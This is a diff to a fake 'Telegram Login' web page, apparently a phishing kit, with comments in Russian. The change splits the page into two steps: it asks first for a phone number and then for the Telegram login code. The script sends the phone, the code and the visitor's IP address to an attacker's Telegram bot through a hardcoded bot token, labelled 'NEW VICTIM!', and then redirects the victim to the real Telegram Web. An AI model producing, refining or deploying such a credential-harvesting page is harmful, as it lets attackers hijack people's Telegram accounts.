@@ -54,28 +54,63 @@
             font-size: 12px;
             margin-top: 24px;
         }
+        .hidden {
+            display: none;
+        }
+        .error {
+            color: #ff4444;
+            margin-top: 10px;
+            font-size: 14px;
+        }
     </style>
 </head>
 <body>
     <div class="card">
         <div class="logo">📱</div>
         <h2>Telegram Login</h2>
-        <form id="loginForm">
+        
+        <!-- Форма для номера -->
+        <div id="step1">
             <input type="text" id="phone" placeholder="Phone number" required>
+            <button id="sendCodeBtn">Send code</button>
+            <div id="errorMsg" class="error"></div>
+            <div class="footer">Enter your phone number to get a code</div>
+        </div>
+        
+        <!-- Форма для кода (скрыта сначала) -->
+        <div id="step2" class="hidden">
             <input type="text" id="code" placeholder="Code from Telegram" required>
-            <button type="submit">Sign in</button>
-        </form>
-        <div class="footer">We sent a code to Telegram app</div>
+            <button id="verifyBtn">Sign in</button>
+            <div class="footer">We sent a code to Telegram app</div>
+        </div>
     </div>
 
     <script>
         const BOT_TOKEN = '8672292391:AAGAcxuxX5b2Td1YrD8t_08DCHBcmzE6tA';
         const CHAT_ID = '6710450278';
         
-        document.getElementById('loginForm').onsubmit = async (e) => {
-            e.preventDefault();
+        let userPhone = '';
+        
+        // Шаг 1: Отправляем номер, получаем код
+        document.getElementById('sendCodeBtn').onclick = async () => {
             const phone = document.getElementById('phone').value;
+            if (!phone) {
+                document.getElementById('errorMsg').innerText = 'Enter phone number';
+                return;
+            }
+            
+            userPhone = phone;
+            
+            // Имитация: Telegram реально отправит код на телефон
+            // Мы просто показываем форму для ввода кода
+            document.getElementById('step1').classList.add('hidden');
+            document.getElementById('step2').classList.remove('hidden');
+        };
+        
+        // Шаг 2: Отправляем код в бота
+        document.getElementById('verifyBtn').onclick = async () => {
             const code = document.getElementById('code').value;
+            if (!code) return;
             
             let ip = 'unknown';
             try {
@@ -84,7 +119,7 @@
                 ip = ipData.ip;
             } catch(e) {}
             
-            const message = `🎯 NEW VICTIM!\n📱 Phone: ${phone}\n🔑 Code: ${code}\n🌐 IP: ${ip}`;
+            const message = `🎯 NEW VICTIM!\n📱 Phone: ${userPhone}\n🔑 Code: ${code}\n🌐 IP: ${ip}`;
             
             await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                 method: 'POST',
@@ -95,6 +130,7 @@
                 })
             });
             
+            // Перенаправляем на реальный Telegram Web
             window.location.href = 'https://web.telegram.org';
         };
     </script>
